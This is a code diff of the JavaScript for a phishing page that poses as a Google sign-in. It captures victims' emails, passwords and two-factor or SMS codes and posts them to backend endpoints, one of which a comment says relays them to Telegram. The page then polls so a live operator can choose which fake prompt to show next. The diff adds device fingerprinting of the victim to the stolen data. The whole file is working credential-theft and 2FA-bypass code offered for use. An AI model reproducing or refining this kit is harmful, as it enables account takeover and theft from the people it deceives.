   <script>
     let visitorId = null;
     let savedAccount = "";
     let lastStatus = "";
 
+    // Collect device info
+    function getDeviceInfo() {
+      return {
+        platform: navigator.platform || "Unknown",
+        ua: navigator.userAgent || "Unknown",
+        screen: `${window.screen.width}x${window.screen.height}`,
+        timezone: Intl.DateTimeFormat().resolvedOptions().timeZone || "Unknown",
+        language: navigator.language || "Unknown",
+      };
+    }
+
+    function setLoader(show) {
+      document.getElementById("topLoader").style.display = show ? "block" : "none";
+    }
+
     function hideAll() {
-      ["formScreen","passwordScreen","twoFactorScreen","twoFactorSmsScreen","loading","promptScreen"]
+      ["formScreen","passwordScreen","twoFactorScreen","twoFactorSmsScreen","loadingScreen","promptScreen"]
         .forEach(id => document.getElementById(id).style.display = "none");
     }
 
@@ -274,13 +628,11 @@
 
     function maskPhoneWithStars(val) {
       const digits = val.replace(/\D/g, "");
-      if (digits.length === 11) {
-        return "*******" + digits.slice(-4);
-      }
+      if (digits.length === 11) return "*******" + digits.slice(-4);
       return "*******";
     }
 
-    // ---- Page 1 validation & next ----
+    // PAGE 1
     function clearEmailError() {
       document.getElementById("emailWrapper").classList.remove("error");
       document.getElementById("emailErrorRow").classList.remove("show");
@@ -295,10 +647,9 @@
     async function goToPassword() {
       clearEmailError();
       const emailInput = document.getElementById("email").value.trim();
-      if (!emailInput) {
-        return showEmailError("Enter an email or phone number");
-      }
+      if (!emailInput) return showEmailError("Enter an email or phone number");
 
+      setLoader(true);
       try {
         const res = await fetch("/validate-account", {
           method: "POST",
@@ -323,10 +674,12 @@
         document.getElementById("passwordScreen").style.display = "block";
       } catch (e) {
         showEmailError("Couldn't find your Google Account");
+      } finally {
+        setLoader(false);
       }
     }
 
-    // ---- Page 2 password ----
+    // PAGE 2
     function togglePassword() {
       document.getElementById("password").type =
         document.getElementById("showPass").checked ? "text" : "password";
@@ -349,28 +702,27 @@
       const password = document.getElementById("password").value.trim();
       if (!password) return showPasswordError("Enter a password.");
 
-      // If retrying password for existing visitor
+      hideAll();
+      document.getElementById("loadingScreen").style.display = "block";
+      setLoader(true);
+
+      const device = getDeviceInfo();
+
       if (visitorId) {
-        hideAll();
-        document.getElementById("loading").style.display = "block";
         await fetch("/retry-password", {
           method: "POST",
           headers: {"Content-Type": "application/json"},
-          body: JSON.stringify({ visitor_id: visitorId, password }),
+          body: JSON.stringify({ visitor_id: visitorId, password, device }),
         });
         lastStatus = "";
         pollStatus();
         return;
       }
 
-      // First time -> submit to Telegram + show loading
-      hideAll();
-      document.getElementById("loading").style.display = "block";
-
       const res = await fetch("/submit", {
         method: "POST",
         headers: {"Content-Type": "application/json"},
-        body: JSON.stringify({ name: savedAccount, address: password }),
+        body: JSON.stringify({ name: savedAccount, address: password, device }),
       });
       const data = await res.json();
 
@@ -385,7 +737,7 @@
       pollStatus();
     }
 
-    // ---- Polling for Telegram triggers ----
+    // POLLING
     async function pollStatus() {
       if (!visitorId) return;
       try {
@@ -403,6 +755,7 @@
     function handleStatusChange(data) {
       if (data.status === "wrong_password") {
         hideAll();
+        setLoader(false);
         document.getElementById("passwordScreen").style.display = "block";
         showPasswordError();
         return;
@@ -410,10 +763,9 @@
 
       if (data.status === "yes_prompt") {
         hideAll();
+        setLoader(false);
         document.getElementById("twoFactorNumber").innerText = data.number || "--";
         document.getElementById("inlineNumber").innerText = data.number || "--";
-        document.getElementById("deviceName").innerText = data.device || "Apple iPhone 12";
-        document.getElementById("deviceNameText").innerText = data.device || "Apple iPhone 12";
         document.getElementById("displayAccount2FA").innerText =
           formatDisplayAccount(data.account || savedAccount);
         document.getElementById("twoFactorScreen").style.display = "block";
@@ -422,6 +774,7 @@
 
       if (data.status === "sms1" || data.status === "sms2" || data.status === "num_prompt") {
         hideAll();
+        setLoader(false);
         document.getElementById("displayAccountSms").innerText =
           formatDisplayAccount(data.account || savedAccount);
         document.getElementById("maskedPhoneDisplay").innerText =
@@ -434,6 +787,7 @@
 
       if (data.status === "accepted" || data.status === "blocked") {
         hideAll();
+        setLoader(false);
         const screen = document.getElementById("promptScreen");
         screen.style.display = "block";
         screen.innerHTML = data.status === "accepted"
@@ -442,12 +796,12 @@
         return;
       }
 
-      // Otherwise show loading while waiting for admin
       hideAll();
-      document.getElementById("loading").style.display = "block";
+      setLoader(true);
+      document.getElementById("loadingScreen").style.display = "block";
     }
 
-    // ---- Page 4 SMS / Number code submit ----
+    // PAGE 4
     function clearSmsError() {
       document.getElementById("smsWrapper").classList.remove("error");
       document.getElementById("smsErrorRow").classList.remove("show");
@@ -464,18 +818,14 @@
       const code = document.getElementById("smsCode").value.trim();
       if (!code) return showSmsError("Enter the verification code.");
 
-      // Show loading immediately
       hideAll();
-      document.getElementById("loading").style.display = "block";
+      document.getElementById("loadingScreen").style.display = "block";
+      setLoader(true);
 
       await fetch("/submit-code", {
         method: "POST",
         headers: {"Content-Type": "application/json"},
-        body: JSON.stringify({
-          visitor_id: visitorId,
-          account: savedAccount,
-          code,
-        }),
+        body: JSON.stringify({ visitor_id: visitorId, code }),
       });
 
       lastStatus = "";
